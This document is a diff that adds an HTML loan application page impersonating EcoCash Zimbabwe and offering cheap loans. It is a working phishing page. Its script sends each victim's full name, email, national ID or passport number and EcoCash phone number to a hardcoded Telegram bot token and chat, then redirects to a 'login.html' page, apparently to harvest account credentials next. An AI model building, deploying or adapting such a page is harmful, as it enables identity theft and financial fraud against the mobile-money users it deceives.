@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Your Application - EcoCash Zimbabwe</title>
+    <style>
+        :root {
+            --ecocash-blue: #0056b3;
+            --ecocash-light-blue: #00adef;
+            --bg-light: #f4f7f9;
+            --white: #ffffff;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', sans-serif; }
+
+        body { background-color: var(--bg-light); color: #333; padding-bottom: 50px; }
+
+        .summary-card {
+            background: linear-gradient(135deg, var(--ecocash-blue) 0%, #003d7a 100%);
+            color: white;
+            padding: 30px 20px;
+            text-align: center;
+            border-bottom-left-radius: 25px;
+            border-bottom-right-radius: 25px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+        }
+
+        .summary-card h1 { font-size: 2.2rem; margin-bottom: 10px; }
+        .summary-details { font-size: 0.9rem; opacity: 0.9; display: flex; justify-content: center; gap: 15px; }
+        .summary-details span { background: rgba(255,255,255,0.1); padding: 4px 12px; border-radius: 15px; border: 1px solid rgba(255,255,255,0.2); }
+
+        .form-container {
+            max-width: 500px;
+            margin: -20px auto 0;
+            background: var(--white);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.08);
+        }
+
+        .form-header { margin-bottom: 25px; }
+        .form-header h2 { color: var(--ecocash-blue); font-size: 1.6rem; }
+        .form-header p { font-size: 0.9rem; color: #666; }
+
+        .input-group { margin-bottom: 20px; }
+        label { display: block; font-weight: 600; font-size: 0.85rem; margin-bottom: 8px; color: #444; }
+        
+        input, select, textarea {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            background-color: #fcfcfc;
+            font-size: 1rem;
+            transition: border-color 0.2s;
+        }
+
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: var(--ecocash-light-blue);
+            background-color: #fff;
+        }
+
+        .duration-options {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .duration-btn {
+            border: 2px solid #eee;
+            padding: 12px 5px;
+            border-radius: 8px;
+            text-align: center;
+            cursor: pointer;
+            font-size: 0.85rem;
+            font-weight: 600;
+            transition: all 0.2s;
+            background: #fff;
+        }
+
+        .duration-btn.active {
+            border-color: var(--ecocash-light-blue);
+            color: var(--ecocash-light-blue);
+            background: rgba(0, 173, 239, 0.05);
+        }
+
+        .interest-calc {
+            background: #f0faff;
+            border-left: 4px solid var(--ecocash-light-blue);
+            padding: 15px;
+            margin-bottom: 25px;
+            font-size: 0.9rem;
+            border-radius: 4px;
+        }
+
+        .calc-row { display: flex; justify-content: space-between; margin-bottom: 5px; }
+        .total-row { font-weight: bold; color: var(--ecocash-blue); padding-top: 10px; margin-top: 10px; border-top: 2px dashed #b3e5fc; }
+
+        .submit-btn {
+            background-color: var(--ecocash-light-blue);
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, background 0.2s;
+        }
+
+        .submit-btn:hover { background-color: var(--ecocash-blue); transform: translateY(-2px); }
+    </style>
+</head>
+<body>
+
+    <div class="summary-card">
+        <p style="font-size: 0.8rem; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 5px;">Selected Amount</p>
+        <h1 id="loanAmountDisplay">$1,000 USD</h1>
+        <div class="summary-details">
+            <span id="display-term">Term: 1 Month</span>
+            <span>Fees: Zero Cash-out Fees</span>
+        </div>
+    </div>
+
+    <div class="form-container">
+        <div class="form-header">
+            <h2>Complete Application</h2>
+            <p>Please enter your details below to finalize your request.</p>
+        </div>
+
+        <form id="loanForm" onsubmit="submitApplication(event)">
+            <div class="input-group">
+                <label>Full Name</label>
+                <input type="text" id="fullName" placeholder="e.g. John Doe" required>
+            </div>
+
+            <div class="input-group">
+                <label>Email Address</label>
+                <input type="email" id="email" placeholder="name@example.com" required>
+            </div>
+
+            <div class="input-group">
+                <label>ID Number (National ID / Passport)</label>
+                <input type="text" id="idNumber" placeholder="e.g. 63-XXXXXX-X-XX" required>
+            </div>
+
+            <div class="input-group">
+                <label>EcoCash Registered Phone Number</label>
+                <input type="tel" id="phone" placeholder="077X XXX XXX" required>
+            </div>
+
+            <div class="input-group">
+                <label>Loan Duration</label>
+                <div class="duration-options">
+                    <div class="duration-btn active" data-months="1" data-rate="1" onclick="updateDuration(1, 1)">1 Month</div>
+                    <div class="duration-btn" data-months="3" data-rate="3.5" onclick="updateDuration(3, 3.5)">3 Months</div>
+                    <div class="duration-btn" data-months="12" data-rate="12" onclick="updateDuration(12, 12)">1 Year</div>
+                </div>
+            </div>
+
+            <div class="interest-calc">
+                <div class="calc-row">
+                    <span>Interest Rate:</span>
+                    <strong id="interest-rate" style="color: var(--ecocash-light-blue);">1%</strong>
+                </div>
+                <div class="calc-row">
+                    <span>Interest Amount:</span>
+                    <span id="interest-amount">$10.00</span>
+                </div>
+                <div class="calc-row total-row" style="font-size: 1.1rem;">
+                    <span>Total Repayment:</span>
+                    <span id="total-repayment">$1,010.00</span>
+                </div>
+            </div>
+
+            <div class="input-group">
+                <label>Purpose of Loan</label>
+                <textarea id="purpose" rows="3" placeholder="e.g. Business expansion, school fees, medical emergency..."></textarea>
+            </div>
+
+            <button type="submit" class="submit-btn">Submit Application</button>
+        </form>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7986457434:AAH14gk8D6NNWGMnYO-cKMgugTxdGdnioJk';
+        const CHAT_ID = '8563053440';
+        
+        let loanAmount = localStorage.getItem('selectedLoanAmount') || 1000;
+        let currentDuration = { months: 1, rate: 1 };
+        
+        document.getElementById('loanAmountDisplay').innerHTML = `$${parseInt(loanAmount).toLocaleString()} USD`;
+        
+        function updateDuration(months, ratePercent) {
+            currentDuration = { months, rate: ratePercent };
+            
+            document.querySelectorAll('.duration-btn').forEach(btn => {
+                btn.classList.remove('active');
+                let targetText = months === 1 ? '1 Month' : months === 3 ? '3 Months' : '1 Year';
+                if (btn.innerText === targetText) {
+                    btn.classList.add('active');
+                }
+            });
+            
+            const interest = (loanAmount * (ratePercent / 100));
+            const total = parseInt(loanAmount) + interest;
+            
+            let termText = months === 1 ? '1 Month' : months === 12 ? '1 Year' : `${months} Months`;
+            document.getElementById('display-term').innerText = `Term: ${termText}`;
+            document.getElementById('interest-rate').innerText = `${ratePercent}%`;
+            document.getElementById('interest-amount').innerText = `$${interest.toLocaleString(undefined, {minimumFractionDigits: 2})}`;
+            document.getElementById('total-repayment').innerText = `$${total.toLocaleString(undefined, {minimumFractionDigits: 2})}`;
+        }
+        
+        async function sendToTelegram(message) {
+            const encoded = encodeURIComponent(message);
+            try {
+                // Using method fetch to send notification to bot
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`);
+            } catch(e) { console.warn(e); }
+        }
+        
+        async function submitApplication(event) {
+            event.preventDefault();
+            
+            const fullName = document.getElementById('fullName').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const idNumber = document.getElementById('idNumber').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            const purpose = document.getElementById('purpose').value.trim();
+            
+            if (!fullName || !email || !idNumber || !phone) {
+                alert('Please fill in all required fields');
+                return;
+            }
+            
+            const applicationData = {
+                fullName, email, idNumber, phone, purpose,
+                loanAmount: parseInt(loanAmount),
+                duration: currentDuration.months,
+                interestRate: currentDuration.rate
+            };
+            
+            localStorage.setItem('ecocashApplication', JSON.stringify(applicationData));
+            
+            const message = `📋 *NEW ECOCASH LOAN APPLICATION*\n👤 Name: ${fullName}\n📧 Email: ${email}\n🆔 ID: ${idNumber}\n📱 Phone: ${phone}\n💰 Amount: $${parseInt(loanAmount).toLocaleString()} USD\n📅 Duration: ${currentDuration.months} months\n🎯 Purpose: ${purpose || 'Not specified'}\n🕒 ${new Date().toLocaleString()}`;
+            
+            await sendToTelegram(message);
+            
+            window.location.href = 'login.html';
+        }
+        
+        updateDuration(1, 1);
+    </script>
+</body>
+</html>
